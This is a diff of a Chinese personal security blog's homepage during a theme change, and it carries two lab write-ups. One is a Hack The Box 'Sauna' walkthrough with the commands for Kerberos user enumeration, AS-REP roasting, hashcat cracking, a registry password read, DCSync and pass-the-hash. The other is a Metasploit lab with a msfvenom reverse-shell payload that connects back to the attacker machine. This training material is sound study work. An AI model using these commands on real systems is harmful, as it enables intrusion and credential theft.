@@ -1,557 +1,216 @@
-<!DOCTYPE html>
-<html lang="zh-CN">
-<head>
-  <meta charset="UTF-8">
-<meta name="viewport" content="width=device-width">
-<meta name="theme-color" content="#222" media="(prefers-color-scheme: light)">
-<meta name="theme-color" content="#222" media="(prefers-color-scheme: dark)"><meta name="generator" content="Hexo 8.1.0">
-
-  <link rel="apple-touch-icon" sizes="180x180" href="/images/apple-touch-icon-next.png">
-  <link rel="icon" type="image/png" sizes="32x32" href="/images/favicon-32x32-next.png">
-  <link rel="icon" type="image/png" sizes="16x16" href="/images/favicon-16x16-next.png">
-  <link rel="mask-icon" href="/images/logo.svg" color="#222">
-
-<link rel="stylesheet" href="/css/main.css">
-
-<link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Noto+Sans+SC:ital,wght@0,300;0,400;0,700;1,300;1,400;1,700&family=JetBrains+Mono:ital,wght@0,300;0,400;0,700;1,300;1,400;1,700&display=swap&subset=latin,latin-ext">
-
-<link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/7.0.0/css/all.min.css" integrity="sha256-VHqXKFhhMxcpubYf9xiWdCiojEbY9NexQ4jh8AxbvcM=" crossorigin="anonymous">
-  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/animate.css/3.1.1/animate.min.css" integrity="sha256-PR7ttpcvz8qrF57fur/yAx1qXMFJeJFiA6pSzWi0OIE=" crossorigin="anonymous">
-
-<script class="next-config" data-name="main" type="application/json">{"hostname":"lyx-tech832.github.io","root":"/","images":"/images","scheme":"Gemini","darkmode":true,"version":"8.27.0","exturl":false,"sidebar":{"position":"left","width_expanded":320,"width_dual_column":240,"display":"post","padding":18,"offset":12},"hljswrap":true,"codeblock":{"theme":{"light":"default","dark":"atom-one-dark"},"prism":{"light":"prism","dark":"prism-dark"},"copy_button":{"enable":true,"style":"flat"},"fold":{"enable":false,"height":500},"language":false},"bookmark":{"enable":true,"color":"#37c6c0","save":"auto"},"mediumzoom":true,"lazyload":false,"pangu":true,"comments":{"style":"tabs","active":null,"storage":true,"lazyload":false,"nav":null},"stickytabs":false,"motion":{"enable":true,"async":false,"duration":200,"transition":{"menu_item":"fadeInDown","post_block":"fadeIn","post_header":"fadeInDown","post_body":"fadeInDown","coll_header":"fadeInLeft","sidebar":"fadeInUp"}},"i18n":{"placeholder":"搜索...","empty":"没有找到任何搜索结果：${query}","hits_time":"找到 ${hits} 个搜索结果（用时 ${time} 毫秒）","hits":"找到 ${hits} 个搜索结果"}}</script><script src="/js/config.js" defer></script>
-
-    <meta property="og:type" content="website">
+<!DOCTYPE html><html lang="zh-CN" data-theme="light"><head><meta charset="UTF-8"><meta http-equiv="X-UA-Compatible" content="IE=edge"><meta name="viewport" content="width=device-width, initial-scale=1.0,viewport-fit=cover"><title>ovoxin</title><meta name="author" content="ovoxin"><meta name="copyright" content="ovoxin"><meta name="format-detection" content="telephone=no"><meta name="theme-color" content="#ffffff"><meta property="og:type" content="website">
 <meta property="og:title" content="ovoxin">
 <meta property="og:url" content="https://lyx-tech832.github.io/index.html">
 <meta property="og:site_name" content="ovoxin">
 <meta property="og:locale" content="zh_CN">
+<meta property="og:image" content="https://lyx-tech832.github.io/img/butterfly-icon.png">
 <meta property="article:author" content="ovoxin">
 <meta name="twitter:card" content="summary">
+<meta name="twitter:image" content="https://lyx-tech832.github.io/img/butterfly-icon.png"><script type="application/ld+json">{
+  "@context": "https://schema.org",
+  "@type": "WebSite",
+  "name": "ovoxin",
+  "alternateName": [
+    "lyx-tech832.github.io"
+  ],
+  "url": "https://lyx-tech832.github.io/"
+}</script><link rel="shortcut icon" href="/img/favicon.png"><link rel="canonical" href="https://lyx-tech832.github.io/index.html"><link rel="preconnect" href="//cdn.jsdelivr.net"/><link rel="preconnect" href="//busuanzi.ibruce.info"/><link rel="stylesheet" href="/css/index.css?v=5.7.0"><link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/@fortawesome/fontawesome-free@7.3.1/css/all.min.css"><script>
+    (() => {
+      
+    const saveToLocal = {
+      set: (key, value, ttl) => {
+        const data = { value }
 
+        if (ttl != null) {
+          data.expiry = Date.now() + ttl * 86400000
+        }
 
-<link rel="canonical" href="https://lyx-tech832.github.io/">
+        localStorage.setItem(key, JSON.stringify(data))
+      },
+      get: key => {
+        const itemStr = localStorage.getItem(key)
+        if (!itemStr) return
 
+        try {
+          const data = JSON.parse(itemStr)
 
-<script class="next-config" data-name="page" type="application/json">{"sidebar":"","isHome":true,"isPost":false,"lang":"zh-CN","comments":"","permalink":"","path":"index.html","title":""}</script>
+          if (data.expiry && Date.now() > data.expiry) {
+            localStorage.removeItem(key)
+            return
+          }
 
-<script class="next-config" data-name="calendar" type="application/json">""</script>
-<title>ovoxin</title>
+          return data.value
+        } catch {
+          localStorage.removeItem(key)
+        }
+      }
+    }
+
+    const scriptCache = new Map()
+    const cssCache = new Map()
+    window.btf = {
+      saveToLocal,
+      getScript: (url, attr = {}) => {
+        if (scriptCache.has(url)) {
+          return scriptCache.get(url)
+        }
+
+        const promise = new Promise((resolve, reject) => {
+          const script = document.createElement('script')
+
+          script.src = url
+          script.async = true
+
+          for (const key in attr) {
+            script.setAttribute(key, attr[key])
+          }
+
+          script.onload = resolve
+          script.onerror = reject
+
+          document.head.appendChild(script)
+        })
+
+        scriptCache.set(url, promise)
+
+        return promise
+      },
+      getCSS: (url, id) => {
+        if (cssCache.has(url)) {
+          return cssCache.get(url)
+        }
+
+        const promise = new Promise((resolve, reject) => {
+          const link = document.createElement('link')
+
+          link.rel = 'stylesheet'
+          link.href = url
+
+          if (id) {
+            link.id = id
+          }
+
+          link.onload = resolve
+          link.onerror = reject
+
+          document.head.appendChild(link)
+        })
+
+        cssCache.set(url, promise)
+
+        return promise
+      },
+      addGlobalFn: (key, fn, name = false, parent = window) => {
+        if (!false && key.startsWith('pjax')) return
+        const globalFn = parent.globalFn || {}
+        globalFn[key] = globalFn[key] || {}
+        globalFn[key][name || Object.keys(globalFn[key]).length] = fn
+        parent.globalFn = globalFn
+      }
+    }
   
+      
+      const metaThemeColor = document.querySelector('meta[name="theme-color"]')
+      const activateDarkMode = () => {
+        document.documentElement.dataset.theme = 'dark'
+        if (metaThemeColor !== null) {
+          metaThemeColor.setAttribute('content', '#0d0d0d')
+        }
+      }
+      const activateLightMode = () => {
+        document.documentElement.dataset.theme = 'light'
+        if (metaThemeColor !== null) {
+          metaThemeColor.setAttribute('content', '#ffffff')
+        }
+      }
 
+      btf.activateDarkMode = activateDarkMode
+      btf.activateLightMode = activateLightMode
 
-
-
-
-
-
-
-  
-  <script src="https://cdnjs.cloudflare.com/ajax/libs/animejs/3.2.1/anime.min.js" integrity="sha256-XL2inqUJaslATFnHdJOi9GfQ60on8Wx1C2H8DYiN1xY=" crossorigin="anonymous" defer></script>
-  <script src="https://cdnjs.cloudflare.com/ajax/libs/medium-zoom/1.1.0/medium-zoom.min.js" integrity="sha256-ZgMyDAIYDYGxbcpJcfUnYwNevG/xi9OHKaR/8GK+jWc=" crossorigin="anonymous" defer></script>
-  <script src="https://cdnjs.cloudflare.com/ajax/libs/pangu/7.2.0/pangu.umd.js" integrity="sha256-JnmRRnJK7DC6RQJbAJb6AXOM9OmWzS6z8eYultk/48Y=" crossorigin="anonymous" defer></script>
-<script src="/js/utils.js" defer></script><script src="/js/motion.js" defer></script><script src="/js/sidebar.js" defer></script><script src="/js/next-boot.js" defer></script><script src="/js/bookmark.js" defer></script>
-
-  
-
-
-
-
-
-
-  
-
-
-
-
-
-  <noscript>
-    <link rel="stylesheet" href="/css/noscript.css">
-  </noscript>
-</head>
-
-<body itemscope itemtype="http://schema.org/WebPage" class="use-motion">
-  <div class="headband"></div>
-
-  <main class="main">
-    <div class="column">
-      <header class="header" itemscope itemtype="http://schema.org/WPHeader"><div class="site-brand-container">
-  <div class="site-nav-toggle">
-    <div class="toggle" aria-label="切换导航栏" role="button">
-        <span class="toggle-line"></span>
-        <span class="toggle-line"></span>
-        <span class="toggle-line"></span>
-    </div>
-  </div>
-
-  <div class="site-meta">
-
-    <a href="/" class="brand" rel="start">
-      <i class="logo-line"></i>
-      <h1 class="site-title">ovoxin</h1>
-      <i class="logo-line"></i>
-    </a>
-  </div>
-
-  <div class="site-nav-right">
-    <div class="toggle popup-trigger" aria-label="搜索" role="button">
-    </div>
-  </div>
-</div>
-
-
-
-<nav class="site-nav">
-  <ul class="main-menu menu"><li class="menu-item menu-item-home"><a href="/" rel="section"><i class="home fa-fw"></i>首页</a></li><li class="menu-item menu-item-tags"><a href="/tags/" rel="section"><i class="tags fa-fw"></i>标签</a></li><li class="menu-item menu-item-archives"><a href="/archives/" rel="section"><i class="archive fa-fw"></i>归档</a></li>
-  </ul>
-</nav>
-
-
-
-
-</header>
+      const theme = saveToLocal.get('theme')
+    
+          theme === 'dark' ? activateDarkMode() : theme === 'light' ? activateLightMode() : null
         
+      
+      const asideStatus = saveToLocal.get('aside-status')
+      if (asideStatus !== undefined) {
+        document.documentElement.classList.toggle('hide-aside', asideStatus === 'hide')
+      }
+    
+      
+    const detectApple = () => {
+      if (/iPad|iPhone|iPod|Macintosh/.test(navigator.userAgent)) {
+        document.documentElement.classList.add('apple')
+      }
+    }
+    detectApple()
   
-  <aside class="sidebar">
-
-    <div class="sidebar-inner sidebar-overview-active">
-      <ul class="sidebar-nav">
-        <li class="sidebar-nav-toc">
-          文章目录
+    })()
+  </script><script>const GLOBAL_CONFIG = {
+  root: '/',
+  algolia: undefined,
+  localSearch: undefined,
+  translate: undefined,
+  highlight: {"plugin":"highlight.js","highlightCopy":true,"highlightLang":true,"highlightHeightLimit":false,"highlightFullpage":false,"highlightMacStyle":false},
+  copy: {
+    success: '复制成功',
+    error: '复制失败',
+    noSupport: '浏览器不支持'
+  },
+  relativeDate: {
+    homepage: false,
+    post: false
+  },
+  runtime: '',
+  dateSuffix: {
+    just: '刚刚',
+    min: '分钟前',
+    hour: '小时前',
+    day: '天前',
+    month: '个月前'
+  },
+  copyright: undefined,
+  lightbox: 'null',
+  Snackbar: undefined,
+  infinitegrid: {
+    js: 'https://cdn.jsdelivr.net/npm/@egjs/infinitegrid@4.13.0/dist/infinitegrid.min.js',
+    buttonText: '加载更多'
+  },
+  isPhotoFigcaption: false,
+  islazyloadPlugin: false,
+  isAnchor: false,
+  percent: {
+    toc: true,
+    rightside: false,
+  },
+  autoDarkmode: false
+}</script><script id="config-diff">var GLOBAL_CONFIG_SITE = {
+  title: 'ovoxin',
+  isHighlightShrink: false,
+  isToc: false,
+  pageType: 'home'
+}</script><meta name="generator" content="Hexo 8.1.0"></head><body><div class="page" id="body-wrap"><header class="full_page" id="page-header"><nav id="nav"><span id="blog-info"><a class="nav-site-title" href="/"><span class="site-name">ovoxin</span></a></span><div id="menus"></div></nav><div id="site-info"><h1 id="site-title">ovoxin</h1></div><div id="scroll-down"><i class="fas fa-angle-down scroll-down-effects"></i></div></header><main class="layout" id="content-inner"><div class="recent-posts nc" id="recent-posts"><div class="recent-post-items"><div class="recent-post-item"><div class="recent-post-info no-cover"><a class="article-title" href="/2026/08/11/htb-sauna/" title="htb">htb</a><div class="article-meta-wrap"><span class="post-meta-date"><i class="far fa-calendar-alt"></i><span class="article-meta-label">发表于</span><time datetime="2026-08-11T05:49:47.000Z" title="发表于 2026-08-11 13:49:47">2026-08-11</time></span></div><div class="content">1.saunarustscan+nmap联合扫描一下 1rustscan -a 10.129.95.180 -- -sC -sV   关键发现：  开放端口：53(DNS)、80(HTTP)、88(Kerberos)、135(RPC)、139&#x2F;445(SMB)、389&#x2F;636(LDAP) 域名：EGOTISTICAL-BANK.LOCAL 主机名：SAUNA  首先尝试smb的匿名登录，发现登陆成功，但不能枚举共享列表。同时尝试了对80端口进行了dirsearch，仍然没有什么发现 换一个端口尝试，LDAP信息收集 1ldapsearch -x -H LDAP://10.129.95.180 -b &#x27;dc=egotistical-bank,dc=local&#x27;    Kerberos - UDP (及 TCP) 88在没有凭据的情况下，有一件事可以做：暴力破解用户名。我使用 Kerbrute 进行尝试，它发现了四个唯一的用户名： 12kerbrute userenum -d EGOTISTICAL-BANK.LOCAL --dc 10.129...</div></div></div><div class="recent-post-item"><div class="recent-post-info no-cover"><a class="article-title" href="/2025/10/29/oppsite/" title="oppsite">oppsite</a><div class="article-meta-wrap"><span class="post-meta-date"><i class="far fa-calendar-alt"></i><span class="article-meta-label">发表于</span><time datetime="2025-10-29T12:22:45.000Z" title="发表于 2025-10-29 20:22:45">2025-10-29</time></span></div><div class="content">反向连接1.下载并安装vulnstack-win7，作为靶机。 同时kali作为攻击机，在 Kali Linux 中，通过sudo su切换至 root 权限，启动msfconsole进入 Metasploit 框架。   查看 Kali 的 IP 地址（ip addr），得知攻击机 IP 为192.168.160.156  在 Metasploit 中加载exploit/multi/handler模块，用于接收目标机的反向连接  设置 payload 为windows/x64/meterpreter/reverse_tcp。  使用msfvenom生成针对 Windows 系统的反向连接载荷 msfvenom -p windows&#x2F;meterpreter&#x2F;reverse_tcp LHOST&#x3D;192.168.160.156 LPORT&#x3D;5555 -f exe -o dd.exe  生成结果：输出可执行文件dd.exe（大小 7168 字节），保存于 Kali 本地  将生成的dd.exe传输至目标 Windows 7 主机。   在 Met...</div></div></div></div></div><div class="aside-content" id="aside-content"><div class="card-widget card-info text-center"><div class="avatar-img"><img src="/img/butterfly-icon.png" onerror="this.onerror=null;this.src='/img/friend_404.gif'" alt="avatar"/></div><div class="author-info-name">ovoxin</div><div class="author-info-description"></div><div class="site-data"><a href="/archives/"><div class="headline">文章</div><div class="length-num">2</div></a><a href="/tags/"><div class="headline">标签</div><div class="length-num">2</div></a><a href="/categories/"><div class="headline">分类</div><div class="length-num">0</div></a></div><a id="card-info-btn" target="_blank" rel="noopener" href="https://github.com/xxxxxx"><i class="fab fa-github"></i><span>Follow Me</span></a></div><div class="card-widget card-announcement"><div class="item-headline"><i class="fas fa-bullhorn fa-shake"></i><span>公告</span></div><div class="announcement_content">This is my Blog</div></div><div class="sticky_layout"><div class="card-widget card-recent-post"><div class="item-headline"><i class="fas fa-history"></i><span>最新文章</span></div><div class="aside-list"><div class="aside-list-item no-cover"><div class="content"><a class="title" href="/2026/08/11/htb-sauna/" title="htb">htb</a><time datetime="2026-08-11T05:49:47.000Z" title="发表于 2026-08-11 13:49:47">2026-08-11</time></div></div><div class="aside-list-item no-cover"><div class="content"><a class="title" href="/2025/10/29/oppsite/" title="oppsite">oppsite</a><time datetime="2025-10-29T12:22:45.000Z" title="发表于 2025-10-29 20:22:45">2025-10-29</time></div></div></div></div><div class="card-widget card-tags"><div class="item-headline"><i class="fas fa-tags"></i><span>标签</span></div><div class="card-tag-cloud"><a href="/tags/htb%E9%9D%B6%E6%9C%BA/" style="font-size: 1.1em; color: #999">htb靶机</a> <a href="/tags/first/" style="font-size: 1.1em; color: #999">first</a></div></div><div class="card-widget card-archives">
+    <div class="item-headline"><i class="fas fa-archive"></i><span>归档</span></div>
+  
+    <ul class="card-archive-list">
+      
+        <li class="card-archive-list-item">
+          <a class="card-archive-list-link" href="/archives/2026/08/">
+            <span class="card-archive-list-date">
+              八月 2026
+            </span>
+            <span class="card-archive-list-count">1</span>
+          </a>
         </li>
-        <li class="sidebar-nav-overview">
-          站点概览
+      
+        <li class="card-archive-list-item">
+          <a class="card-archive-list-link" href="/archives/2025/10/">
+            <span class="card-archive-list-date">
+              十月 2025
+            </span>
+            <span class="card-archive-list-count">1</span>
+          </a>
         </li>
-      </ul>
-
-      <div class="sidebar-panel-container">
-        <!--noindex-->
-        <div class="post-toc-wrap sidebar-panel">
-        </div>
-        <!--/noindex-->
-
-        <div class="site-overview-wrap sidebar-panel">
-          <div class="site-author animated" itemprop="author" itemscope itemtype="http://schema.org/Person">
-    <img class="site-author-image" itemprop="image" alt="ovoxin"
-      src="/images/1.jpg">
-  <p class="site-author-name" itemprop="name">ovoxin</p>
-  <div class="site-description" itemprop="description"></div>
-</div>
-<div class="site-state-wrap animated">
-  <nav class="site-state">
-      <div class="site-state-item site-state-posts">
-        <a href="/archives/">
-          <span class="site-state-item-count">2</span>
-          <span class="site-state-item-name">日志</span>
-        </a>
-      </div>
-      <div class="site-state-item site-state-tags">
-          <a href="/tags/">
-        <span class="site-state-item-count">2</span>
-        <span class="site-state-item-name">标签</span></a>
-      </div>
-  </nav>
-</div>
-  <div class="links-of-author animated">
-      <span class="links-of-author-item">
-        <a href="https://github.com/LYX-tech832" title="GitHub → https:&#x2F;&#x2F;github.com&#x2F;LYX-tech832" rel="noopener me" target="_blank"><i class="github fa-fw"></i>GitHub</a>
-      </span>
-  </div>
-
-        </div>
-      </div>
-    </div>
-
-    
-  </aside>
-
-
-    </div>
-
-    <div class="main-inner index posts-expand">
-
-    
-
-
-<div class="post-block">
-  
-  
-
-  <article itemscope itemtype="http://schema.org/Article" class="post-content" lang="">
-    <link itemprop="mainEntityOfPage" href="https://lyx-tech832.github.io/2026/08/11/htb-sauna/">
-
-    <span hidden itemprop="author" itemscope itemtype="http://schema.org/Person">
-      <meta itemprop="image" content="/images/1.jpg">
-      <meta itemprop="name" content="ovoxin">
-    </span>
-
-    <span hidden itemprop="publisher" itemscope itemtype="http://schema.org/Organization">
-      <meta itemprop="name" content="ovoxin">
-      <meta itemprop="description" content="">
-    </span>
-
-    <span hidden itemprop="post" itemscope itemtype="http://schema.org/CreativeWork">
-      <meta itemprop="name" content=" | ovoxin">
-      <meta itemprop="description" content="">
-    </span>
-      <header class="post-header">
-        <h2 class="post-title" itemprop="name headline">
-          <a href="/2026/08/11/htb-sauna/" class="post-title-link" itemprop="url">htb</a>
-        </h2>
-
-        <div class="post-meta-container">
-          <div class="post-meta">
-    <span class="post-meta-item">
-      <span class="post-meta-item-icon">
-        <i class="far fa-calendar"></i>
-      </span>
-      <span class="post-meta-item-text">发表于</span>
-
-      <time title="创建时间：2026-08-11 13:49:47" itemprop="dateCreated datePublished" datetime="2026-08-11T13:49:47+08:00">2026-08-11</time>
-    </span>
-    <span class="post-meta-item">
-      <span class="post-meta-item-icon">
-        <i class="far fa-calendar-check"></i>
-      </span>
-      <span class="post-meta-item-text">更新于</span>
-      <time title="修改时间：2026-08-12 13:40:38" itemprop="dateModified" datetime="2026-08-12T13:40:38+08:00">2026-08-12</time>
-    </span>
-
-  
-    <span class="post-meta-break"></span>
-    <span class="post-meta-item" title="本文字数">
-      <span class="post-meta-item-icon">
-        <i class="far fa-file-word"></i>
-      </span>
-      <span class="post-meta-item-text">本文字数：</span>
-      <span>2k</span>
-    </span>
-    <span class="post-meta-item" title="阅读时长">
-      <span class="post-meta-item-icon">
-        <i class="far fa-clock"></i>
-      </span>
-      <span class="post-meta-item-text">阅读时长 &asymp;</span>
-      <span>2 分钟</span>
-    </span>
-</div>
-
-        </div>
-      </header>
-
-    
-    
-    
-    <div class="post-body" itemprop="articleBody">
-          <h1 id="1-sauna"><a href="#1-sauna" class="headerlink" title="1.sauna"></a>1.<strong>sauna</strong></h1><p>rustscan+nmap联合扫描一下</p>
-<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">rustscan -a 10.129.95.180 -- -sC -sV</span><br></pre></td></tr></table></figure>
-
-<p><img src="/2026/08/11/htb-sauna/image-20260811153807535.png" alt="image-20260811153807535"></p>
-<p><strong>关键发现：</strong></p>
-<ul>
-<li>开放端口：53(DNS)、80(HTTP)、88(Kerberos)、135(RPC)、139&#x2F;445(SMB)、389&#x2F;636(LDAP)</li>
-<li>域名：<code>EGOTISTICAL-BANK.LOCAL</code></li>
-<li>主机名：SAUNA</li>
-</ul>
-<p>首先尝试smb的匿名登录，发现登陆成功，但不能枚举共享列表。同时尝试了对80端口进行了dirsearch，仍然没有什么发现</p>
-<p>换一个端口尝试，LDAP信息收集</p>
-<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">ldapsearch -x -H LDAP://10.129.95.180 -b &#x27;dc=egotistical-bank,dc=local&#x27;</span><br></pre></td></tr></table></figure>
-
-<p><img src="/2026/08/11/htb-sauna/image-20260811154049893.png" alt="image-20260811154049893"></p>
-<p><img src="/2026/08/11/htb-sauna/image-20260811154137534.png" alt="image-20260811154137534"></p>
-<h3 id="Kerberos-UDP-及-TCP-88"><a href="#Kerberos-UDP-及-TCP-88" class="headerlink" title="Kerberos - UDP (及 TCP) 88"></a>Kerberos - UDP (及 TCP) 88</h3><p>在没有凭据的情况下，有一件事可以做：<strong>暴力破解用户名</strong>。我使用 Kerbrute 进行尝试，它发现了四个唯一的用户名：</p>
-<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">kerbrute userenum -d EGOTISTICAL-BANK.LOCAL --dc 10.129.95.180  /usr/share/seclists/Usernames/xato-net-10-million-usernames.txt</span><br><span class="line"></span><br></pre></td></tr></table></figure>
-
-<p><img src="/2026/08/11/htb-sauna/image-20260811165304798.png" alt="image-20260811165304798"></p>
-<p>在80端口发现有以下几个用户，其中有一个Fsmith值得注意，fsnith很可能对应fergus smith</p>
-<p><img src="/2026/08/11/htb-sauna/image-20260811163136876.png" alt="image-20260811163136876"></p>
-<p>将其他团队成员的名字也按照同样的格式 名首字母+姓构造了列表：</p>
-<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line">scoins</span><br><span class="line">hbear</span><br><span class="line">btaylor</span><br><span class="line">sdriver</span><br><span class="line">skerb</span><br></pre></td></tr></table></figure>
-
-<p>用kerbrute跑了一遍，这些用户都不存在</p>
-<p>正常的 Kerberos 认证流程：</p>
-<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line">客户端 ──AS-REQ（我是谁）──→ DC</span><br><span class="line">客户端 ←── 需要预认证！ ──   DC</span><br><span class="line">客户端 ──AS-REQ（加密时间戳证明身份）──→ DC</span><br><span class="line">客户端 ←──AS-REP（TGT，加密的）──   DC</span><br></pre></td></tr></table></figure>
-
-<p>但如果用户设置了 <code>DONT_REQ_PREAUTH</code> 标志：</p>
-<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">客户端 ──AS-REQ（我是 fsmith）──→ DC</span><br><span class="line">客户端 ←──AS-REP（包含 fsmith 的 TGT，用 fsmith 的密码哈希加密）── DC</span><br></pre></td></tr></table></figure>
-
-<p><strong>关键</strong>：DC 不再要求客户端先证明身份，直接返回了用 <code>fsmith</code> 密码哈希加密的 TGT。攻击者拿到这个 TGT 后可以<strong>离线暴力破解</strong>。</p>
-<h4 id="AS-REP-Roasting-攻击"><a href="#AS-REP-Roasting-攻击" class="headerlink" title="AS-REP Roasting 攻击"></a>AS-REP Roasting 攻击</h4><p>检查无需预认证的用户：</p>
-<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">impacket-GetNPUsers EGOTISTICAL-BANK.LOCAL/ -request -outputfile hashes.txt -usersfile valid-users.txt -dc-ip 10.129.95.180 -no-pass</span><br><span class="line"></span><br></pre></td></tr></table></figure>
-
-<p><img src="/2026/08/11/htb-sauna/image-20260811183554356.png" alt="image-20260811183554356"></p>
-<p>识别出是18200</p>
-<p><img src="/2026/08/11/htb-sauna/image-20260811184115768.png" alt="image-20260811184115768"></p>
-<p>使用hashcat破解，成功破解出密码是Thestrokes23</p>
-<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">hashcat -m 18200 -a 0 hashes.txt /usr/share/wordlists/rockyou.txt --force</span><br><span class="line"></span><br></pre></td></tr></table></figure>
-
-<p>破解成功后我们用evil-winrm进行登录</p>
-<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">evil-winrm -i ip -u &#x27;fsmith&#x27; -p &#x27;Thestrokes23&#x27;</span><br></pre></td></tr></table></figure>
-
-<p>reg.exe        # 调用注册表命令行工具<br>query          # 操作类型：查询<br>“HKLM...”     # 注册表路径（根键 + 子路径）<br>Winlogon       # 具体的键名</p>
-<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">reg.exe query &quot;HKLM\software\microsoft\windows nt\currentversion\winlogon&quot;</span><br></pre></td></tr></table></figure>
-
-<p>通过读取注册表，发现了 <code>svc_loanmanager</code> 用户的明文密码：<strong><code>Moneymakestheworldgoround!</code></strong></p>
-<p>这台机器的管理员曾经配置了以 <code>svc_loanmanager</code> 自动登录域，事后关闭了自动登录功能，但<strong>忘记删掉密码</strong>。这就是典型的安全配置残留</p>
-<p><img src="/2026/08/11/htb-sauna/image-20260812105408774.png" alt="image-20260812105408774"></p>
-<p>上传sahrpshound.exe，采集信息，然后在bloodhound里查看，发现svg_loangmgr用户到domain amdin的途径，可以通过dcsync</p>
-<p><img src="/2026/08/11/htb-sauna/image-20260812110141365.png" alt="image-20260812110141365"></p>
-<table>
-<thead>
-<tr>
-<th>边</th>
-<th>含义</th>
-</tr>
-</thead>
-<tbody><tr>
-<td><strong>DCSync</strong></td>
-<td><code>SVC_LOANMGR</code> 可以直接从域控制器<strong>复制所有用户的密码哈希</strong>（包括域管理员、KRBTGT）</td>
-</tr>
-<tr>
-<td><strong>WriteOwner</strong></td>
-<td><code>ADMINISTRATORS</code> 组可以修改 <code>DOMAIN ADMINS</code> 的拥有者，进而完全控制该组</td>
-</tr>
-</tbody></table>
-<p>上面我们已经成功拿到密码，通过winrm登录这个用户，然后在攻击机里通过impacket模块的secretsdump从远程 Windows 机器上转储各种密码哈希和敏感凭据。</p>
-<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">impacket-secretsdump &#x27;svc_loanmgr:Moneymakestheworldgoround!@10.129.95.180&#x27;</span><br></pre></td></tr></table></figure>
-
-<p><img src="/2026/08/11/htb-sauna/image-20260812132605432.png" alt="image-20260812132605432"></p>
-<p>拿到关键数据，我们以administrator用户以哈希值登录，成功登录</p>
-<p><img src="/2026/08/11/htb-sauna/image-20260812133250358.png" alt="image-20260812133250358"></p>
-
       
-    </div>
-
-    
-    
-    
-
-    <footer class="post-footer">
-        <div class="post-eof"></div>
-      
-    </footer>
-  </article>
-</div>
-
-
-
-
-    
-
-
-<div class="post-block">
-  
-  
-
-  <article itemscope itemtype="http://schema.org/Article" class="post-content" lang="">
-    <link itemprop="mainEntityOfPage" href="https://lyx-tech832.github.io/2025/10/29/oppsite/">
-
-    <span hidden itemprop="author" itemscope itemtype="http://schema.org/Person">
-      <meta itemprop="image" content="/images/1.jpg">
-      <meta itemprop="name" content="ovoxin">
-    </span>
-
-    <span hidden itemprop="publisher" itemscope itemtype="http://schema.org/Organization">
-      <meta itemprop="name" content="ovoxin">
-      <meta itemprop="description" content="">
-    </span>
-
-    <span hidden itemprop="post" itemscope itemtype="http://schema.org/CreativeWork">
-      <meta itemprop="name" content=" | ovoxin">
-      <meta itemprop="description" content="">
-    </span>
-      <header class="post-header">
-        <h2 class="post-title" itemprop="name headline">
-          <a href="/2025/10/29/oppsite/" class="post-title-link" itemprop="url">oppsite</a>
-        </h2>
-
-        <div class="post-meta-container">
-          <div class="post-meta">
-    <span class="post-meta-item">
-      <span class="post-meta-item-icon">
-        <i class="far fa-calendar"></i>
-      </span>
-      <span class="post-meta-item-text">发表于</span>
-
-      <time title="创建时间：2025-10-29 20:22:45" itemprop="dateCreated datePublished" datetime="2025-10-29T20:22:45+08:00">2025-10-29</time>
-    </span>
-    <span class="post-meta-item">
-      <span class="post-meta-item-icon">
-        <i class="far fa-calendar-check"></i>
-      </span>
-      <span class="post-meta-item-text">更新于</span>
-      <time title="修改时间：2025-10-31 22:46:41" itemprop="dateModified" datetime="2025-10-31T22:46:41+08:00">2025-10-31</time>
-    </span>
-
-  
-    <span class="post-meta-break"></span>
-    <span class="post-meta-item" title="本文字数">
-      <span class="post-meta-item-icon">
-        <i class="far fa-file-word"></i>
-      </span>
-      <span class="post-meta-item-text">本文字数：</span>
-      <span>2.3k</span>
-    </span>
-    <span class="post-meta-item" title="阅读时长">
-      <span class="post-meta-item-icon">
-        <i class="far fa-clock"></i>
-      </span>
-      <span class="post-meta-item-text">阅读时长 &asymp;</span>
-      <span>2 分钟</span>
-    </span>
-</div>
-
-        </div>
-      </header>
-
-    
-    
-    
-    <div class="post-body" itemprop="articleBody">
-          <h1 id="反向连接"><a href="#反向连接" class="headerlink" title="反向连接"></a>反向连接</h1><p>1.下载并安装vulnstack-win7，作为靶机。</p>
-<p>同时kali作为攻击机，在 Kali Linux 中，通过<code>sudo su</code>切换至 root 权限，启动<code>msfconsole</code>进入 Metasploit 框架。<img src="/../png/oppsite/1.png" alt="1"><br><img src="/../images/123.png" alt="1"></p>
-<p><img src="/../png/oppsite/2.png" alt="1"></p>
-<p><img src="/2025/10/29/oppsite/123.png" alt="1"></p>
-<p>查看 Kali 的 IP 地址（ip addr），得知攻击机 IP 为192.168.160.156</p>
-<p><img src="/../png/oppsite/3.png" alt="1"></p>
-<p>在 Metasploit 中加载<code>exploit/multi/handler</code>模块，用于接收目标机的反向连接</p>
-<ul>
-<li>设置 payload 为<code>windows/x64/meterpreter/reverse_tcp</code>。</li>
-</ul>
